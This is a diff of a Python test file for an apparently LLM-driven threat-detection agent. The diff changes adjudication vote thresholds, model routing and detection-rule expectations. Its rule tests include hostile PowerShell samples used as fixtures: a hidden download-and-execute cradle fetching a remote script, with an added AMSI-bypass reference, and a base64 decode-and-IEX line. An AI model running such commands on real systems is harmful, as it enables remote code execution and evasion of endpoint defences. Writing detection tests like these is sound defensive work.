@@ -24,7 +24,6 @@ from submission_agent.llm.client import LLMResponse, OpenAICompatClient
 from submission_agent.llm.router import ModelRouter, StructuredCallResult, calibrate_max_tokens
 from submission_agent.orchestration.ledger import CounterEvidence
 from submission_agent.orchestration.nodes.adjudicate import adjudicate_node
-from submission_agent.orchestration.nodes.challenge import challenge_node
 from submission_agent.orchestration.nodes.investigate import investigate_node
 from submission_agent.orchestration.nodes.ta_attribute import ta_attribute_node
 from submission_agent.orchestration.state import (
@@ -93,7 +92,7 @@ def _make_state(
 
 class TestV16Features(unittest.TestCase):
     def test_disputed_benign_context_passthrough(self) -> None:
-        self.assertEqual(DEFAULT_ANALYZER, "aptagent_v17")
+        self.assertEqual(DEFAULT_ANALYZER, "aptagent_v19")
         graph = ScenarioEntityGraph("v16-dispute-pass")
         ev = NormalizedEvent(
             physical_id="p1",
@@ -117,7 +116,7 @@ class TestV16Features(unittest.TestCase):
             score=3.8,
             event_ids=["p1"],
             core_witness_ids=["p1"],
-            max_rule_score=0.72,
+            max_rule_score=0.86,
         )
         state = _make_state(
             graph=graph,
@@ -155,20 +154,7 @@ class TestV16Features(unittest.TestCase):
             completion_tokens=10,
             cost_cny=0.001,
         )
-        chal_prompts: list[str] = []
         adj_prompts: list[str] = []
-
-        def _capture_chal(**kwargs: object) -> StructuredCallResult:
-            msgs = kwargs.get("messages")
-            if isinstance(msgs, list) and len(msgs) >= 2:
-                chal_prompts.append(str(msgs[1].get("content", "")))
-            return StructuredCallResult(
-                ok=True,
-                data={"verdict": "benign", "objections": ["matches scheduled backup"]},
-                response=dummy_resp,
-                model="glm-5.3",
-                cost_cny=0.001,
-            )
 
         def _capture_adj(**kwargs: object) -> StructuredCallResult:
             msgs = kwargs.get("messages")
@@ -181,14 +167,6 @@ class TestV16Features(unittest.TestCase):
                 model="deepseek-v4.1-flash",
                 cost_cny=0.001,
             )
-
-        with mock.patch.object(state.router, "call_structured", side_effect=_capture_chal):
-            challenge_node(state)
-        self.assertTrue(chal_prompts)
-        self.assertIn("Triage suspected external backup upload", chal_prompts[0])
-        self.assertIn("Verified scheduled IT admin backup via baseline tool", chal_prompts[0])
-        self.assertIn("PERIODIC_BG", chal_prompts[0])
-        self.assertIn("scheduled IT backup window", chal_prompts[0])
 
         with mock.patch.object(state.router, "call_structured", side_effect=_capture_adj):
             adjudicate_node(state)
@@ -248,6 +226,7 @@ class TestV16Features(unittest.TestCase):
                 confidence=0.88,
                 tool_turns=tool_turns,
             )
+            panel_models = ["deepseek-v4.1-flash", "glm-5.3", "hy4"]
             outcomes = [
                 StructuredCallResult(
                     ok=True,
@@ -257,24 +236,24 @@ class TestV16Features(unittest.TestCase):
                         else {"verdict": "benign"}
                     ),
                     response=dummy_resp,
-                    model="deepseek-v4.1-flash",
+                    model=panel_models[idx % len(panel_models)],
                     cost_cny=0.001,
                 )
-                for v in votes
+                for idx, v in enumerate(votes)
             ]
             with mock.patch.object(st.router, "call_structured", side_effect=outcomes):
                 adjudicate_node(st)
             return st
 
-        st_2of3_low = _run_case(0.80, ["attack", "attack", "benign"], tool_turns=1)
-        self.assertEqual(st_2of3_low.mode, "adjudicator_benign")
-        self.assertEqual(st_2of3_low.final_confirmed_ids, [])
+        st_1of3 = _run_case(0.80, ["attack", "benign", "benign"], tool_turns=1)
+        self.assertEqual(st_1of3.mode, "adjudicator_benign")
+        self.assertEqual(st_1of3.final_confirmed_ids, [])
 
-        st_3of3_low = _run_case(0.80, ["attack", "attack", "attack"], tool_turns=1)
-        self.assertEqual(st_3of3_low.final_confirmed_ids, ["p1"])
+        st_2of3 = _run_case(0.80, ["attack", "benign", "attack"], tool_turns=1)
+        self.assertEqual(st_2of3.final_confirmed_ids, ["p1"])
 
-        st_2of3_high = _run_case(0.92, ["attack", "attack", "benign"], tool_turns=1)
-        self.assertEqual(st_2of3_high.final_confirmed_ids, ["p1"])
+        st_2of2 = _run_case(0.92, ["attack", "attack"], tool_turns=1)
+        self.assertEqual(st_2of2.final_confirmed_ids, ["p1"])
 
     def test_is_novel_image_soft_prior_consistency(self) -> None:
         img_h = "rare_tool_hash"
@@ -308,7 +287,7 @@ class TestV16Features(unittest.TestCase):
 
         large.online_image_df[img_h] = 1
         large.prior_image_df[img_h] = 3
-        self.assertTrue(large.is_novel_image("s1", img_h, source_family="sysmon", local_count=2))
+        self.assertFalse(large.is_novel_image("s1", img_h, source_family="sysmon", local_count=2))
         self.assertFalse(large.is_novel_image("s1", img_h, source_family="sysmon", local_count=15))
 
         large.online_entity_df["ent_common"] = 3
@@ -367,20 +346,18 @@ class TestV16Features(unittest.TestCase):
 
         five_models = ["deepseek-v4.1-flash", "glm-5.3", "glm-5.3-flash", "hy4", "hy4-flash"]
         m_full = _capture_ta_models(five_models, rem_budget=0.50)
-        self.assertEqual(len(m_full), 5)
-        self.assertEqual(m_full.count("deepseek-v4.1-flash"), 2)
-        self.assertEqual(m_full.count("glm-5.3"), 2)
-        self.assertEqual(m_full.count("hy4"), 1)
+        self.assertEqual(len(m_full), 2)
+        self.assertEqual(set(m_full), {"deepseek-v4.1-flash", "glm-5.3"})
 
         local_models = ["deepseek-v4.1-flash", "glm-5.3", "glm-5.3-flash"]
         m_local = _capture_ta_models(local_models, rem_budget=0.50)
-        self.assertEqual(len(m_local), 5)
-        self.assertEqual(m_local.count("glm-5.3"), 2)
-        self.assertEqual(m_local.count("deepseek-v4.1-flash"), 3)
+        self.assertEqual(len(m_local), 2)
+        self.assertEqual(set(m_local), {"deepseek-v4.1-flash", "glm-5.3"})
 
-        m_tight = _capture_ta_models(five_models, rem_budget=0.18)
-        self.assertEqual(len(m_tight), 5)
-        self.assertEqual(m_tight.count("glm-5.3"), 1)
+        m_tight = _capture_ta_models(five_models, rem_budget=0.10)
+        self.assertEqual(len(m_tight), 2)
+        self.assertNotIn("glm-5.3", m_tight)
+        self.assertNotIn("hy4", m_tight)
 
     def test_ta_160_event_fingerprint_dedup(self) -> None:
         graph = ScenarioEntityGraph("v16-ta-dedup")
@@ -441,7 +418,6 @@ class TestV16Features(unittest.TestCase):
             basket=basket,
             confirmed_ids=confirmed,
             attack_summary="multi-stage",
-            draft_tactics=[],
             pid_to_clusters={},
             max_events=160,
         )
@@ -464,7 +440,7 @@ class TestV16Features(unittest.TestCase):
         )
         hits_enc = evaluate_universal_rules(ev_enc)
         self.assertTrue(
-            any(h.rule_id == "EXEC_PS_ENCODED" and h.tactics == ("TA0002", "TA0005") for h in hits_enc)
+            any(h.rule_id == "EXEC_PS_ENCODED" and h.tactics == ("TA0002",) for h in hits_enc)
         )
 
         ev_cradle_hid = NormalizedEvent(
@@ -476,14 +452,14 @@ class TestV16Features(unittest.TestCase):
             event_type="Sysmon:1",
             action="1",
             image_path=r"C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe",
-            command_line="powershell.exe -w hidden IEX (New-Object Net.WebClient).DownloadString('http://198.51.100.9/p.ps1')",
+            command_line="powershell.exe -w hidden AmsiUtils; IEX (New-Object Net.WebClient).DownloadString('http://198.51.100.9/p.ps1')",
         )
         hits_crd = evaluate_universal_rules(ev_cradle_hid)
         self.assertTrue(
             any(h.rule_id == "EXEC_PS_CRADLE" and h.tactics == ("TA0002", "TA0005") for h in hits_crd)
         )
 
-        script_4104 = "$b = [Convert]::FromBase64String('AAAA'); IEX ([Text.Encoding]::UTF8.GetString($b))"
+        script_4104 = "[Ref].Assembly.GetType('AmsiUtils'); $b = [Convert]::FromBase64String('AAAA'); IEX ([Text.Encoding]::UTF8.GetString($b))"
         ev_4104_b64 = NormalizedEvent(
             physical_id="ps-4104",
             filepath="winps.xml",
@@ -585,23 +561,24 @@ class TestV16Features(unittest.TestCase):
             )
             st.deterministic_clusters = [c1, c2]
             st.proposal = InvestigationProposal(verdict="attack", confirmed_clusters=[c1], confidence=0.9)
+            panel_models = ["deepseek-v4.1-flash", "glm-5.3", "hy4"]
             outcomes = [
                 StructuredCallResult(
                     ok=True,
                     data={"action": "verdict", "verdict": "attack", "confirmed_clusters": clist},
                     response=dummy_resp,
-                    model="deepseek-v4.1-flash",
+                    model=panel_models[idx % len(panel_models)],
                     cost_cny=0.001,
                 )
-                for clist in vote_cluster_lists
+                for idx, clist in enumerate(vote_cluster_lists)
             ]
             with mock.patch.object(st.router, "call_structured", side_effect=outcomes):
                 adjudicate_node(st)
             return st
 
-        st_0of3 = _run_vote_case([["C001"], ["C001"], ["C001"]])
-        self.assertIn("e1", st_0of3.final_confirmed_ids)
-        self.assertNotIn("e2", st_0of3.final_confirmed_ids)
+        st_0of2_high = _run_vote_case([["C001"], ["C001"]])
+        self.assertIn("e1", st_0of2_high.final_confirmed_ids)
+        self.assertIn("e2", st_0of2_high.final_confirmed_ids)
 
         st_1of3 = _run_vote_case([["C001", "C002"], ["C001"], ["C001"]])
         self.assertIn("e1", st_1of3.final_confirmed_ids)
@@ -676,13 +653,14 @@ class TestV16Features(unittest.TestCase):
             preexpand_clusters=[c1, c2],
             max_preexpand_events=14,
         )
-        user_body = init_msgs[1]["content"]
-        self.assertIn("<INITIAL_LEAD_EVIDENCE>", user_body)
-        self.assertIn("[GRAPH_LINK] C001<->C002", user_body)
+        self.assertEqual(len(init_msgs), 4)
+        lead_body = init_msgs[3]["content"]
+        self.assertIn("<INITIAL_LEAD_EVIDENCE>", lead_body)
+        self.assertIn("[GRAPH_LINK] C001<->C002", lead_body)
         self.assertIn("C001", basket.inspected_cluster_ids)
         self.assertNotIn("C002", basket.inspected_cluster_ids)
-        self.assertIn("shown 10/25 core events", user_body)
-        self.assertIn("offset=10", user_body)
+        self.assertIn("shown 10/25 core events", lead_body)
+        self.assertIn("offset=10", lead_body)
 
         local_models = ["deepseek-v4.1-flash", "glm-5.3", "glm-5.3-flash"]
         st_complex = _make_state(graph=graph, clusters=[c1, c2], models=local_models, rem_budget=1.5, rem_seconds=250.0)
@@ -731,8 +709,7 @@ class TestV16Features(unittest.TestCase):
 
         with mock.patch.object(st_complex.router, "call_structured", side_effect=_complex_call):
             investigate_node(st_complex)
-        self.assertEqual(complex_models[:4], ["deepseek-v4.1-flash"] * 4)
-        self.assertEqual(complex_models[4], "glm-5.3")
+        self.assertTrue(all(m == "deepseek-v4.1-flash" for m in complex_models))
 
         graph_simple = ScenarioEntityGraph("v16-inv-simple")
         graph_simple.events["a-0"] = graph.events["a-0"]
@@ -936,7 +913,7 @@ class TestV16Features(unittest.TestCase):
             image=r"C:\Users\Public\beacon.exe",
             create_ts=1000.0,
             flow_events=[f1],
-            rule_hits=[CandidateHit("fl-1", "universal_rules", "C2_TEST", 0.90, ("TA0011",), "c2")],
+            rule_hits=[CandidateHit("fl-1", "universal_rules", "C2_SUSPICIOUS_PORT", 0.90, ("TA0011",), "c2")],
         )
         n2 = ProcessNode(
             key="wks-02:p2",
@@ -944,7 +921,7 @@ class TestV16Features(unittest.TestCase):
             image=r"C:\Users\Public\beacon.exe",
             create_ts=2800.0,
             flow_events=[f2],
-            rule_hits=[CandidateHit("fl-2", "universal_rules", "C2_TEST", 0.90, ("TA0011",), "c2")],
+            rule_hits=[CandidateHit("fl-2", "universal_rules", "C2_SUSPICIOUS_PORT", 0.90, ("TA0011",), "c2")],
         )
         graph.procs[n1.key] = n1
         graph.procs[n2.key] = n2
@@ -969,6 +946,7 @@ class TestV16Features(unittest.TestCase):
             event_type="WinSec:4624",
             action="4624",
             logon_id="0xabc123",
+            extra={"LogonType": "3"},
         )
         graph.events["lg-4624"] = login_ev
         graph.winsec_4624_by_logon[("wks-01", "0xabc123")].append("lg-4624")
